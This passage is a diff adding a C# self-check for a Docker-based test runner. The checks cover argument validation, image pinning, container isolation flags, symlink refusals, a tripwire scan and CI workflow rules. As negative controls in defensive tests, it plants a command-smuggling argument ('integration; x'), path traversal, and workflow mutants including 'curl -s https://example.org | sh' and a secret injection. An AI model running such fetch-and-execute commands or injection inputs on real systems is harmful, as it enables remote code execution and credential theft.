@@ -1,0 +1,750 @@
+using System.Diagnostics;
+using System.Runtime.InteropServices;
+using System.Text;
+using System.Text.RegularExpressions;
+
+namespace LinqRunner;
+
+// The self-check (Architecture Decision v5 R4.7): a C# port of the 40-assertion shell self-check of 72efb3c, no shell, no test-framework package.
+// self-check-core needs no engine: argument validation, stale-binary, pull and invocation policy through a docker stand-in on PATH, static scans,
+// the tripwire with positive controls. self-check adds the engine-dependent assertions (stage verdicts, fixtures, mutants, isolation probes).
+internal static class SelfCheck
+{
+    private sealed class Failure(string message) : Exception(message);
+
+    private const string PinnedDigest = "c7445f141c04f1a6b454181bd098dcfa606c61ba0bd213d0a702489e5bd4cd71";
+    private const string PinnedSdk = "10.0.100";
+
+    private static int assertions, skipped;
+    private static string root = string.Empty, tmp = string.Empty;
+    private static readonly string[] Owed =
+    [
+        "non-root results exchange emulation on a Docker volume (shell assertion 'results exchange works for a non-root invoker'): needs a volume-subpath mount shim in the stand-in; owed, first hosted Linux run (LINQ-25) is its real test",
+        "'tools copy failure stops stage' and 'tool compiler failure lacks runner marker': obsolete by design (the tool is delivered embedded and read-only; there is no copy step); the compiler-error visibility case is ported",
+        "'unit zero tests' baseline case: obsolete (the library now has a test project); zero-test rejection is covered by the forged and zero fixtures",
+    ];
+
+    private static void Pass(string text) { assertions++; Console.WriteLine("PASS: " + text); }
+    private static void Skip(string text) { skipped++; Console.WriteLine("SKIP: " + text); }
+    private static void Require(bool condition, string message) { if (!condition) throw new Failure(message); }
+
+    [DllImport("libc")] private static extern int kill(int pid, int signal);
+
+    internal enum Slice { Core, Verdict, Full }
+
+    internal static int Run(string rootPath, Slice slice)
+    {
+        root = rootPath;
+        tmp = Path.Combine(Cli.TempBase(), "linq12-selfcheck." + Guid.NewGuid().ToString("N")[..8]);
+        Directory.CreateDirectory(tmp);
+        var full = slice == Slice.Full;
+        var before = full ? Snapshot() : string.Empty;
+        try
+        {
+            if (slice != Slice.Verdict) Core_();
+            if (slice == Slice.Verdict) EngineVerdict();
+            if (full)
+            {
+                Engine();
+                Require(Snapshot() == before, "host tree changed");
+                Pass("host tree unchanged");
+            }
+            foreach (var item in Owed) Console.WriteLine("OWED: " + item);
+            Console.WriteLine($"SELF-CHECK: exit 0, {assertions} assertions, {skipped} skipped, {Owed.Length} owed ({(full ? "full" : slice == Slice.Verdict ? "verdict slice, engine" : "core slice, no engine")})");
+            return 0;
+        }
+        catch (Failure failure) { Console.Error.WriteLine("FAIL: " + failure.Message); return 1; }
+        finally { try { Directory.Delete(tmp, true); } catch (Exception) { } }
+    }
+
+    // ---- helpers -------------------------------------------------------------------------------------------------------------------------
+
+    private static (int Code, string Output) Exec(string file, IEnumerable<string> argv, string? cwd = null, IDictionary<string, string>? env = null, string? stdin = null)
+    {
+        var start = new ProcessStartInfo(file) { UseShellExecute = false, RedirectStandardOutput = true, RedirectStandardError = true, RedirectStandardInput = stdin != null };
+        if (cwd != null) start.WorkingDirectory = cwd;
+        foreach (var arg in argv) start.ArgumentList.Add(arg);
+        if (env != null) foreach (var pair in env) start.Environment[pair.Key] = pair.Value;
+        using var process = Process.Start(start)!;
+        var stdout = process.StandardOutput.ReadToEndAsync();
+        var stderr = process.StandardError.ReadToEndAsync();
+        if (stdin != null) { process.StandardInput.Write(stdin); process.StandardInput.Close(); }
+        process.WaitForExit();
+        return (process.ExitCode, stdout.Result + stderr.Result);
+    }
+
+    private static string RealDocker => DockerClient.Find() ?? throw new Failure("docker client not found on PATH");
+
+    private static string Snapshot()
+    {
+        var (_, status) = Exec("git", ["status", "--porcelain", "--ignored"], root);
+        var hashes = new StringBuilder(status);
+        foreach (var file in Directory.EnumerateFiles(root, "*", SearchOption.AllDirectories).Where(f => !f.Contains("/.git/") && !f.Contains("/artifacts/")).OrderBy(f => f, StringComparer.Ordinal))
+            hashes.Append(file).Append(' ').Append(Convert.ToHexString(System.Security.Cryptography.SHA256.HashData(File.ReadAllBytes(file)))).Append('\n');
+        return hashes.ToString();
+    }
+
+    // A copy of the working tree as the runner copies it (tracked plus non-ignored untracked files) with its own copy of the binary, so a
+    // mutant never touches the checkout and the binary's root resolution finds the copy.
+    private static string MakeTree(string name)
+    {
+        var tree = Path.Combine(tmp, name);
+        var (code, list) = Exec("git", ["ls-files", "-co", "--exclude-standard", "-z"], root);
+        Require(code == 0, "git ls-files failed");
+        foreach (var relative in list.Split('\0', StringSplitOptions.RemoveEmptyEntries))
+        {
+            var source = Path.Combine(root, relative);
+            if (!File.Exists(source)) continue;
+            var target = Path.Combine(tree, relative);
+            Directory.CreateDirectory(Path.GetDirectoryName(target)!);
+            File.Copy(source, target, true);
+        }
+        var binary = Path.Combine(tree, "artifacts", "runner", "linq-runner");
+        Directory.CreateDirectory(Path.GetDirectoryName(binary)!);
+        File.Copy(Environment.ProcessPath!, binary, true);
+        File.SetUnixFileMode(binary, (UnixFileMode)0b111_101_101);
+        return tree;
+    }
+
+    private static string MakeStub(string name, params string[] scenario)
+    {
+        var directory = Path.Combine(tmp, name);
+        Directory.CreateDirectory(directory);
+        foreach (var tool in new[] { "docker", "dotnet", "python", "python3", "pip" })
+            if (tool == "docker" || name.StartsWith("shims", StringComparison.Ordinal))
+            {
+                var path = Path.Combine(directory, tool);
+                File.Copy(Environment.ProcessPath!, path, true);
+                File.SetUnixFileMode(path, (UnixFileMode)0b111_101_101);
+            }
+        File.WriteAllLines(Path.Combine(directory, "scenario"), scenario.Append("real=" + RealDocker));
+        return directory;
+    }
+
+    private static List<List<string>> Calls(string stub) =>
+        File.Exists(Path.Combine(stub, "calls.log")) ? Core.DecodeCalls(File.ReadAllBytes(Path.Combine(stub, "calls.log"))) : [];
+
+    private static (int Code, string Output) RunRunner(string tree, string[] args, string? stub = null, IDictionary<string, string>? env = null, string? cwd = null)
+    {
+        var merged = new Dictionary<string, string>(env ?? new Dictionary<string, string>());
+        if (stub != null) merged["PATH"] = stub + ":" + Environment.GetEnvironmentVariable("PATH");
+        return Exec(Path.Combine(tree, "artifacts", "runner", "linq-runner"), args, cwd ?? tree, merged);
+    }
+
+    // ---- assertions that need no engine --------------------------------------------------------------------------------------------------
+
+    private static void Core_()
+    {
+        var tree = MakeTree("core-tree");
+        var stub = MakeStub("stub-args", "info=99");
+        foreach (var arg in new[] { "unknown", "", "integration; x", "../x", "Integration", "--help", "curl", "ui" })
+        {
+            var (code, output) = RunRunner(tree, [arg], stub);
+            Require(code != 0 && output.Contains("Usage:"), $"argument [{arg}] accepted or without usage");
+        }
+        Require(RunRunner(tree, [], stub).Output.Contains("Usage:"), "missing argument accepted");
+        Require(RunRunner(tree, ["lint", "unit"], stub).Output.Contains("Usage:"), "extra argument accepted");
+        Require(Calls(stub).Count == 0, "invalid arguments called Docker");
+        Pass("argument validation precedes Docker (closed vocabulary, exactly one argument)");
+
+        var unavailable = RunRunner(tree, ["lint"], null, new Dictionary<string, string> { ["DOCKER_HOST"] = "unix:///nonexistent" });
+        Require(unavailable.Code != 0 && unavailable.Output.Contains("runner: Docker daemon unavailable"), "unavailable daemon accepted or without runner marker");
+        Pass("unavailable daemon");
+
+        foreach (var code in new[] { 125, 126, 127 })
+        {
+            var notStarted = MakeStub($"stub-fail-{code}", $"run={code}");
+            var (actual, output) = RunRunner(tree, ["production"], notStarted);
+            Require(actual == code && output.Split('\n').Contains($"runner: docker run failed (exit {code})"), $"Docker run failure {code} marker");
+            var started = MakeStub($"stub-started-{code}", $"run={code}", "started=1");
+            (actual, output) = RunRunner(tree, ["production"], started);
+            Require(actual == code && !output.Contains("runner: docker run failed"), $"stage exit {code} propagation or misreport");
+        }
+        Pass("Docker run failures and stage exit codes");
+
+        var absent = MakeStub("stub-absent", "absent=1", "run=0");
+        var absentOutput = RunRunner(tree, ["production"], absent);
+        var absentCalls = Calls(absent);
+        Require(absentOutput.Code == 0 && absentCalls.Count(c => c[0] == "pull") == 1 && absentCalls.Any(c => c.SequenceEqual(["pull", "-q", Pin.ImageRef])) && absentCalls.Any(c => c[0] == "run"), "absent image was not pulled once before run");
+        var failedPull = MakeStub("stub-pull-fail", "absent=1", "pull=1", "run=0");
+        var failedOutput = RunRunner(tree, ["production"], failedPull);
+        Require(failedOutput.Code != 0 && failedOutput.Output.Contains("runner: image pull failed") && !Calls(failedPull).Any(c => c[0] == "run"), "pull failure still ran a container");
+        var present = MakeStub("stub-present", "run=0");
+        RunRunner(tree, ["production"], present);
+        Require(!Calls(present).Any(c => c[0] == "pull"), "present image was pulled");
+        Pass("image pull policy: only the pinned digest, only when absent, failure stops the run");
+
+        var policy = MakeStub("stub-policy", "run=0");
+        var policyOutput = RunRunner(tree, ["security"], policy);
+        var runs = Calls(policy).Where(c => c[0] == "run").ToList();
+        Require(policyOutput.Code == 0 && runs.Count == 2, $"security uses two containers (got {runs.Count})");
+        foreach (var run in runs)
+        {
+            var line = string.Join(' ', run);
+            Require(line.Contains("--network none --pull never --cap-drop ALL --security-opt no-new-privileges") && run.Contains(Pin.ImageRef), "run line misses a constant flag or the pinned reference");
+            for (var i = 0; i < run.Count - 1; i++)
+                if (run[i] == "-e") Require(Regex.IsMatch(run[i + 1], "^DOTNET_[A-Z_]+=."), "environment allowlist");
+        }
+        Require(runs[1].Contains("-i") && string.Join(' ', runs[1]).Contains("dst=/results,readonly") && string.Join(' ', runs[1]).Contains("dst=/tool,readonly") && !string.Join(' ', runs[1]).Contains("dst=/source"), "checker mount isolation");
+        Require(string.Join(' ', runs[0]).Contains("dst=/source,readonly") && string.Join(' ', runs[0]).Contains("dst=/tool,readonly"), "stage container mounts");
+        Require(!Calls(policy).Any(c => c[0] is "build" or "buildx" or "commit" or "load" or "import" or "tag"), "forbidden docker verb");
+        Require(policyOutput.Output.Split('\n').Count(l => l.StartsWith("IMAGE: ref=", StringComparison.Ordinal)) == 1, "IMAGE line count");
+        Pass("docker invocation policy through the PATH stand-in (flags, pin, env allowlist, second container isolation)");
+
+        var args = new[] { "run", "--x y", "line\nbreak", "-leading", "" };
+        Require(Core.DecodeCalls(Encoding.UTF8.GetBytes(Core.EncodeCall(args) + Core.EncodeCall(["info"])))[0].SequenceEqual(args), "stub record lossy");
+        Pass("stand-in call records are length-safe (spaces, newlines, leading dashes, empty arguments)");
+
+        var shims = MakeStub("shims", "run=0");
+        RunRunner(tree, ["production"], shims);
+        Require(!File.Exists(Path.Combine(shims, "host-tool-called")), "host tool was invoked");
+        Exec(Path.Combine(shims, "python3"), ["-c", "x"]);
+        Require(File.Exists(Path.Combine(shims, "host-tool-called")), "host-tool detector positive control");
+        Pass("no host SDK or interpreter invocation (with positive control)");
+
+        var stale = MakeTree("stale-tree");
+        File.AppendAllText(Path.Combine(stale, "docker", "test", "runner", "Pin.cs"), "// one byte of drift\n");
+        var staleStub = MakeStub("stub-stale", "run=0");
+        var staleResult = RunRunner(stale, ["production"], staleStub);
+        Require(staleResult.Code != 0 && staleResult.Output.Contains("runner: runner binary is stale; rebuild with the bootstrap in docker/test/README.md") && Calls(staleStub).Count == 0, "stale binary accepted");
+        File.Copy(Path.Combine(root, "docker", "test", "runner", "Pin.cs"), Path.Combine(stale, "docker", "test", "runner", "Pin.cs"), true);
+        File.WriteAllText(Path.Combine(stale, "docker", "test", "runner", "Extra.cs"), "// a file the binary does not embed\n");
+        Require(RunRunner(stale, ["production"], staleStub).Output.Contains("stale"), "extra source file not detected");
+        Pass("stale-binary check fails closed before any container starts (changed file, extra file)");
+
+        AotRecordChecks();
+        SignalChecks();
+        StaticScans();
+        TripwireChecks();
+        WorkflowChecks();
+    }
+
+    // aot-bootstrap writes its image record on the host as the operator: a mocked successful build must write it, and a symlink at the record or at its directory must be refused untouched.
+    private static void AotRecordChecks()
+    {
+        var clean = MakeTree("aot-clean-tree");
+        var made = RunRunner(clean, ["aot-bootstrap"], MakeStub("stub-aot", "build=0"));
+        var record = Path.Combine(clean, "docker", "aot", "obj", "image-id");
+        Require(made.Code == 0 && File.Exists(record) && Core.IsImageId(File.ReadAllText(record).Trim()), "aot-bootstrap positive control failed: " + made.Output);
+        const string Refusal = "runner: refusing to write the AOT image record through a symlink";
+
+        var fileLink = MakeTree("aot-filelink-tree");
+        var objectDirectory = Path.Combine(fileLink, "docker", "aot", "obj");
+        Directory.CreateDirectory(objectDirectory);
+        var victim = Path.Combine(objectDirectory, "victim.txt");
+        File.WriteAllText(victim, "keep");
+        File.CreateSymbolicLink(Path.Combine(objectDirectory, "image-id"), victim);
+        var recordLink = RunRunner(fileLink, ["aot-bootstrap"], MakeStub("stub-aot-file", "build=0"));
+        Require(recordLink.Code != 0 && recordLink.Output.Contains(Refusal) && File.ReadAllText(victim) == "keep", "aot-bootstrap wrote through a symlinked image record: " + recordLink.Output);
+
+        var directoryLink = MakeTree("aot-dirlink-tree");
+        var outside = Path.Combine(tmp, "aot-outside");
+        Directory.CreateDirectory(outside);
+        File.CreateSymbolicLink(Path.Combine(directoryLink, "docker", "aot", "obj"), outside);
+        var objectLink = RunRunner(directoryLink, ["aot-bootstrap"], MakeStub("stub-aot-dir", "build=0"));
+        Require(objectLink.Code != 0 && objectLink.Output.Contains(Refusal) && !Directory.EnumerateFileSystemEntries(outside).Any(), "aot-bootstrap wrote through a symlinked obj directory: " + objectLink.Output);
+        Pass("aot-bootstrap writes its image record (mocked build) and refuses a symlinked record or obj directory (positive control and two negatives)");
+    }
+
+    private static string Tail(string text) => text.Length <= 1500 ? text : "..." + text[^1500..];
+
+    private static string Read(string relative) => File.ReadAllText(Path.Combine(root, relative));
+
+    private static void StaticScans()
+    {
+        var files = Directory.EnumerateFiles(Path.Combine(root, "docker", "test", "runner"), "*.cs", SearchOption.AllDirectories)
+            .Where(p => !p.Contains("/tools/", StringComparison.Ordinal) && !p.EndsWith("SelfCheck.cs", StringComparison.Ordinal) && !p.EndsWith("Tripwire.cs", StringComparison.Ordinal) && !p.EndsWith("Aot.cs", StringComparison.Ordinal) && !p.EndsWith("DockerStub.cs", StringComparison.Ordinal) && !p.EndsWith("Workflow.cs", StringComparison.Ordinal) && !p.EndsWith("AotProof.cs", StringComparison.Ordinal)).ToDictionary(p => p, File.ReadAllText);
+        files[Path.Combine(root, "docker/test/README.md")] = Read("docker/test/README.md");
+        List<string> Violations(IDictionary<string, string> sources)
+        {
+            var found = new List<string>();
+            foreach (var (path, text) in sources)
+            {
+                if (path.EndsWith(".md")) continue;
+                if (Regex.IsMatch(text, @"docker (build|buildx|commit|load|import)\b|""(build|buildx|commit|load|import)""")) found.Add(path + ": docker build/commit/load/import");
+                foreach (Match network in Regex.Matches(text, @"--network[ =""]+(\w+)")) if (network.Groups[1].Value != "none") found.Add(path + ": --network " + network.Groups[1].Value);
+                foreach (Match pull in Regex.Matches(text, @"docker pull [^\r\n]*")) found.Add(path + ": " + pull.Value);
+            }
+            return found;
+        }
+        Require(Violations(files).Count == 0, "V1 static scan: " + string.Join("; ", Violations(files)));
+        var mutants = new[] { "docker build -q .", "--network bridge", "--network custom", "docker pull alpine", "docker commit x" };
+        foreach (var mutant in mutants)
+        {
+            var copy = new Dictionary<string, string>(files) { ["mutant.cs"] = "// " + mutant };
+            Require(Violations(copy).Count != 0, $"V1 mutant [{mutant}] accepted");
+        }
+        Require(!Directory.Exists(Path.Combine(root, "docker", "test", "Dockerfile")) && !File.Exists(Path.Combine(root, "docker", "test", "Dockerfile")), "Dockerfile present under docker/test");
+        // The pin: Pin.cs, the README bootstrap line and global.json agree, each pair with its own mutant; expected values are written here independently.
+        var readme = Read("docker/test/README.md");
+        var global = Read("global.json");
+        bool Agree(string pin, string readmeText, string globalText) =>
+            pin == $"mcr.microsoft.com/dotnet/sdk:{PinnedSdk}@sha256:{PinnedDigest}" && readmeText.Contains($"sdk:{PinnedSdk}@sha256:{PinnedDigest}") && Regex.IsMatch(globalText, "\"version\"\\s*:\\s*\"" + Regex.Escape(PinnedSdk) + "\"");
+        Require(Agree(Pin.ImageRef, readme, global), "Pin.cs, README and global.json disagree with the expected pin");
+        Require(!Agree(Pin.ImageRef.Replace(PinnedDigest, new string('a', 64)), readme, global), "pin mutant (Pin.cs) accepted");
+        Require(!Agree(Pin.ImageRef, readme.Replace(PinnedDigest, new string('a', 64)), global), "pin mutant (README) accepted");
+        Require(!Agree(Pin.ImageRef, readme, global.Replace(PinnedSdk, "10.0.999")), "pin mutant (global.json) accepted");
+        Require(!Agree(Pin.ImageRef.Replace("@sha256:" + PinnedDigest, string.Empty), readme, global), "tag-only pin mutant accepted");
+        Pass("static scans V1 and pin agreement with mutants (build, network, pull, Dockerfile, digest in Pin.cs/README/global.json)");
+    }
+
+    private static void TripwireChecks()
+    {
+        var files = Tripwire.TrackedFiles(root);
+        if (files == null) { Skip("tripwire over the tip tree: not a git checkout"); return; }
+        var violations = Tripwire.Scan(files);
+        Require(violations.Count == 0, "tripwire on the tip tree: " + string.Join("; ", violations));
+        var planted = new (string Path, string? Text, string Kind)[]
+        {
+            ("x/run.sh", "echo", "shell script"), ("x/tool.py", "print", "python script"), ("a/Dockerfile", "FROM x", "Dockerfile"), ("bin/hook", "#!/bin/sh\n", "interpreter line"),
+            ("src/A.cs", "Process.Start(\"python3\", \"x\");", "python spawn"), ("src/B.cs", "new ProcessStartInfo(\"sh\")", "shell start"),
+            ("src/C.csproj", "<Target Name=\"t\"><Exec Command=\"x\" /></Target>", "MSBuild Exec"), ("src/D.csproj", "<PackageReference Include=\"IronPython\" />", "IronPython"),
+            ("src/E.json", "{\"hook\":\"pip install x\"}", "pip"), ("src/F.cs", "var p = \"pythonnet\";", "pythonnet"),
+            ("x/RUN.SH", "echo", "upper-case shell script"), ("x/TOOL.Py", "print", "mixed-case Python script"), ("a/DOCKERFILE", "FROM x", "upper-case Dockerfile"), ("a/sample.Dockerfile", "FROM x", "Dockerfile by extension"),
+            ("src/G.CS", "new ProcessStartInfo(\"sh\")", "upper-case .CS shell start"),
+        };
+        foreach (var (path, text, kind) in planted)
+            Require(Tripwire.Scan([new Tripwire.Entry(path, text)]).Count != 0, $"tripwire positive control missed: {kind}");
+        Require(Tripwire.Scan([new Tripwire.Entry("docs/note.md", "do not use python or .sh"), new Tripwire.Entry("src/Ok.cs", "Console.WriteLine(1);"), new Tripwire.Entry("docker/aot/Dockerfile", "FROM x")]).Count == 0, "tripwire flagged a clean sample");
+        // Every tracked workflow file is held to the grammar (B-F3): the tip tree is clean, a second file, an unreadable file and an empty inventory are not.
+        var workflowReadme = Read("docker/test/README.md");
+        Require(Tripwire.WorkflowViolations(files, workflowReadme).Count == 0, "workflow grammar on the tip tree: " + string.Join("; ", Tripwire.WorkflowViolations(files, workflowReadme)));
+        var ci = files.First(f => f.Path == ".github/workflows/ci.yml");
+        var second = Tripwire.WorkflowViolations([.. files, new Tripwire.Entry(".github/workflows/second.yml", "name: second\non: push\njobs:\n  x:\n    runs-on: ubuntu-latest\n")], workflowReadme);
+        Require(second.Any(v => v.StartsWith(".github/workflows/second.yml:", StringComparison.Ordinal)), "a second tracked workflow file was not held to the grammar");
+        var unreadable = Tripwire.WorkflowViolations([.. files.Where(f => f.Path != ci.Path), new Tripwire.Entry(ci.Path, null)], workflowReadme);
+        Require(unreadable.Count != 0, "a workflow entry without readable text (NUL byte) was accepted");
+        Require(Tripwire.WorkflowViolations(files.Where(f => !f.Path.StartsWith(".github/workflows/", StringComparison.Ordinal)).ToList(), workflowReadme).Count != 0, "an empty workflow inventory was accepted");
+        Pass($"tripwire: {files.Count} tracked files clean; {planted.Length} planted violations flagged; documentation and the recorded Dockerfile exception not flagged");
+    }
+
+    // The workflow's rules are a closed grammar (Workflow.cs); a clean file passes and each planted mutation breaks at least one rule.
+    private static void WorkflowChecks()
+    {
+        var path = ".github/workflows/ci.yml";
+        if (!File.Exists(Path.Combine(root, path))) { Skip("workflow rules: no .github/workflows/ci.yml in this checkout"); return; }
+        var text = Encoding.UTF8.GetString(File.ReadAllBytes(Path.Combine(root, path)));
+        var bootstrap = Workflow.CanonicalBootstrap(Read("docker/test/README.md"));
+        Require(bootstrap != null, "README bootstrap line not found");
+        var clean = Workflow.Check(path, text, bootstrap);
+        Require(clean.Count == 0, "workflow rules: " + string.Join("; ", clean));
+        var sha = Regex.Match(text, "actions/checkout@([0-9a-f]{40})").Groups[1].Value;
+        var mutants = new (string Name, string Text)[]
+        {
+            ("action pinned by tag", text.Replace(sha, "v7")), ("action pinned by short sha", text.Replace(sha, sha[..12])),
+            ("second action", text.Replace("  lint:\n", "  lint:\n    # x\n").Replace("      - name: lint\n", "      - uses: actions/setup-dotnet@" + sha + " # v1.0.0\n      - name: lint\n")),
+            ("no permissions block", text.Replace("permissions:\n  contents: read\n", string.Empty)), ("write token", text.Replace("contents: read", "contents: write")),
+            ("job-level permissions", text.Replace("    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses", "    permissions: write-all\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - uses")),
+            ("pull_request_target", text.Replace("  workflow_dispatch:\n", "  pull_request_target:\n  workflow_dispatch:\n")), ("schedule trigger", text.Replace("  workflow_dispatch:\n", "  schedule:\n    - cron: '0 0 * * *'\n  workflow_dispatch:\n")),
+            ("secret", text.Replace("      - name: lint\n        run: |\n", "      - name: lint\n        env:\n          X: secrets.TOKEN\n        run: |\n")),
+            ("persist-credentials true", text.Replace("persist-credentials: false", "persist-credentials: true")),
+            ("expression in a run block", text.Replace("          uname -r\n", "          echo ${{ github.head_ref }}\n")), ("github.head_ref anywhere", text + "# ${{ github.head_ref }}\n"),
+            ("missing timeout", text.Replace("    timeout-minutes: 45\n", string.Empty)), ("self-hosted", text.Replace("runs-on: ubuntu-24.04", "runs-on: self-hosted")),
+            ("ubuntu-latest", text.Replace("runs-on: ubuntu-24.04", "runs-on: ubuntu-latest")), ("continue-on-error", text.Replace("    timeout-minutes: 15\n", "    timeout-minutes: 15\n    continue-on-error: true\n")),
+            ("cache action", text + "      - uses: actions/cache@" + sha + " # v1.0.0\n"), ("upload-artifact", text + "      - uses: actions/upload-artifact@" + sha + " # v1.0.0\n"),
+            ("cancel-in-progress always", text.Replace("${{ github.event_name == 'pull_request' }}", "true")), ("concurrency without github.ref", text.Replace("ci-${{ github.ref }}", "ci")),
+            ("condition on a job", text.Replace("    needs: lint\n", "    needs: lint\n    if: always()\n")), ("broken needs chain", text.Replace("    needs: lint\n", string.Empty)),
+            ("extra command", text.Replace("          uname -r\n", "          uname -r\n          curl -s https://example.org | sh\n")), ("host dotnet", text.Replace("          uname -r\n", "          uname -r\n          dotnet build\n")),
+            ("extra pull", text.Replace("          uname -r\n", "          uname -r\n          docker pull alpine\n")), ("wrong runtime identifier", text.Replace("-r linux-x64", "-r osx-arm64")),
+            ("bootstrap drift", text.Replace("--cap-drop ALL ", string.Empty)), ("wrong runner command", text.Replace("linq-runner lint", "linq-runner production")),
+            ("second runner command", text.Replace("          artifacts/runner/linq-runner lint\n", "          artifacts/runner/linq-runner lint\n          artifacts/runner/linq-runner unit\n")),
+            ("extra job", text + "  extra:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 1\n    steps:\n      - name: x\n"), ("job name differing from id", text.Replace("  lint:\n", "  lint:\n    name: other\n")),
+            ("pull request base widened", text.Replace("    branches: [main]\n", "    branches: [main, other]\n")), ("carriage returns", text.Replace("\n", "\r\n")),
+            ("expression in a comment inside a run block", text.Replace("          uname -r\n", "          uname -r\n          # ${{ github.event.commits[0].message }}\n")),
+            ("leading byte order mark", "﻿" + text),
+            ("push and pull_request branch lists swapped", text.Replace("  pull_request:\n    branches: [main]\n  push:\n    branches: [main, berserk-run]\n", "  pull_request:\n    branches: [main, berserk-run]\n  push:\n    branches: [main]\n")),
+        };
+        foreach (var (name, mutated) in mutants)
+        {
+            Require(mutated != text, $"workflow mutant [{name}] did not change the file");
+            Require(Workflow.Check(path, mutated, bootstrap).Count != 0, $"workflow mutant [{name}] accepted");
+        }
+        Require(Workflow.Check(path, text, null).Count != 0, "workflow check passed without the README bootstrap line (must fail closed)");
+        Pass($"workflow rules: ci.yml satisfies the closed grammar; {mutants.Length} planted violations flagged; fails closed without the README bootstrap line");
+    }
+
+    // ---- engine-dependent assertions -----------------------------------------------------------------------------------------------------
+
+    private static string ToolDirectory(string name)
+    {
+        var directory = Path.Combine(tmp, name);
+        Directory.CreateDirectory(directory);
+        foreach (var resource in StaleBinary.Names("runner/tools/"))
+            File.WriteAllBytes(Path.Combine(directory, resource["runner/tools/".Length..]), StaleBinary.Read(resource)!);
+        return directory;
+    }
+
+    // One container started exactly like a stage container (same constant flags, pinned reference), with the source and the tool mounted read-only.
+    private static (int Code, string Output) InContainer(string tool, IEnumerable<string> command, IEnumerable<string>? extraMounts = null, string? source = null)
+    {
+        var mounts = new List<string> { Core.Mount(source ?? root, "/source", true), Core.Mount(tool, "/tool", true) };
+        if (extraMounts != null) mounts.AddRange(extraMounts);
+        var (code, output, error) = DockerClient.Capture(Core.ContainerArgv(Pin.ImageRef, mounts, command, false).ToArray());
+        return (code, output + error);
+    }
+
+    private static (int Code, string Output) Stage(string tree, string stage, string? stub = null) => RunRunner(tree, [stage], stub);
+
+    private static void UseSolution(string tree, string project) =>
+        File.WriteAllText(Path.Combine(tree, "Linq.Lite.slnx"), $"<Solution><Project Path=\"{project}\" /></Solution>\n");
+
+    // The container checker (RunnerTools verdict arms): fixtures, red-first controls, and the mount refusals. Needs the engine and the pinned image.
+    private static void Verdict(string tool)
+    {
+        // global.json and TRX fixtures through the container checker
+        foreach (var fixture in Directory.EnumerateFiles(Path.Combine(root, "docker", "test", "fixtures", "global"), "*.json").Select(Path.GetFileName))
+        {
+            var (code, output) = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "sdk-version", "/source/docker/test/fixtures/global/" + fixture]);
+            Require(code != 0 && output.Contains("runner:"), $"global fixture {fixture}");
+        }
+        Pass("invalid global.json fixtures");
+        foreach (var fixture in new[] { "passed", "zero", "malformed", "failed", "trx-error", "trx-timeout", "trx-aborted", "trx-notexecuted" })
+        {
+            var (code, _) = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx", "/source/docker/test/fixtures/" + fixture]);
+            Require(fixture == "passed" ? code == 0 : code != 0, $"{fixture} TRX fixture");
+        }
+        var missing = Path.Combine(tmp, "empty-results");
+        Directory.CreateDirectory(missing);
+        Require(InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx", "/results"], [Core.Mount(missing, "/results", true)]).Code != 0, "missing TRX directory accepted");
+        var shaped = Path.Combine(tmp, "shaped-results");
+        Directory.CreateDirectory(Path.Combine(shaped, "x.trx"));
+        File.Copy(Path.Combine(root, "docker", "test", "fixtures", "passed", "result.trx"), Path.Combine(shaped, "ok.trx"));
+        var directoryEntry = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx", "/results"], [Core.Mount(shaped, "/results", true)]);
+        Require(directoryEntry.Code != 0 && directoryEntry.Output.Contains("TRX entry is a directory or symlink"), "TRX directory entry accepted");
+        var linked = Path.Combine(tmp, "linked-results");
+        Directory.CreateDirectory(linked);
+        File.Copy(Path.Combine(root, "docker", "test", "fixtures", "passed", "result.trx"), Path.Combine(linked, "ok.trx"));
+        File.CreateSymbolicLink(Path.Combine(linked, "link.trx"), "ok.trx");
+        var symlink = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx", "/results"], [Core.Mount(linked, "/results", true)]);
+        Require(symlink.Code != 0 && symlink.Output.Contains("TRX entry is a directory or symlink"), "TRX symlink accepted");
+        var deep = Path.Combine(tmp, "deep-results");
+        Directory.CreateDirectory(deep);
+        File.WriteAllText(Path.Combine(deep, "deep.trx"), string.Concat(Enumerable.Repeat("<x>", 2000)) + string.Concat(Enumerable.Repeat("</x>", 2000)));
+        var depth = InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx", "/results"], [Core.Mount(deep, "/results", true)]);
+        Require(depth.Code != 0 && depth.Output.Contains("TRX nesting exceeds 64 levels"), "deep TRX did not hit the depth limit");
+        Pass("TRX fixtures, directory entry, symlink, deep nesting");
+
+        // Counters and console text can be coherent while the TRX itself records a failure: the checker must also read the per-result and summary outcomes.
+        (int Code, string Output) VerifiedTrx(string name, string results, string summaryOutcome)
+        {
+            var directory = Path.Combine(tmp, "verified-" + name);
+            Directory.CreateDirectory(directory);
+            File.WriteAllText(Path.Combine(directory, "case.trx"),
+                $"<TestRun><Results>{results}</Results><TestDefinitions><UnitTest name=\"Fixture\" storage=\"Fixture.dll\" /></TestDefinitions>" +
+                $"<ResultSummary{summaryOutcome}><Counters total=\"1\" executed=\"1\" passed=\"1\" failed=\"0\" /></ResultSummary></TestRun>");
+            File.WriteAllText(Path.Combine(directory, "assemblies.txt"), "Fixture.dll\n");
+            File.WriteAllText(Path.Combine(directory, "console.txt"), "Passed!  - Failed: 0, Passed: 1, Skipped: 0, Total: 1\n");
+            return InContainer(tool, ["dotnet", "run", "/tool/RunnerTools.cs", "--", "trx-verified", "/results", "/results/console.txt"], [Core.Mount(directory, "/results", true)]);
+        }
+        const string PassedRow = "<UnitTestResult testName=\"Fixture\" outcome=\"Passed\" />";
+        var coherent = VerifiedTrx("control", PassedRow, " outcome=\"Completed\"");
+        Require(coherent.Code == 0 && coherent.Output.Contains("Executed 1 tests; failed 0."), "coherent verified TRX control rejected: " + coherent.Output);
+        foreach (var (name, results, summary, message) in new[]
+        {
+            ("failed-row", "<UnitTestResult testName=\"Fixture\" outcome=\"Failed\" />", " outcome=\"Completed\"", "result outcome 'Failed'"),
+            ("notexecuted-row", "<UnitTestResult testName=\"Fixture\" outcome=\"NotExecuted\" />", " outcome=\"Completed\"", "result outcome 'NotExecuted'"),
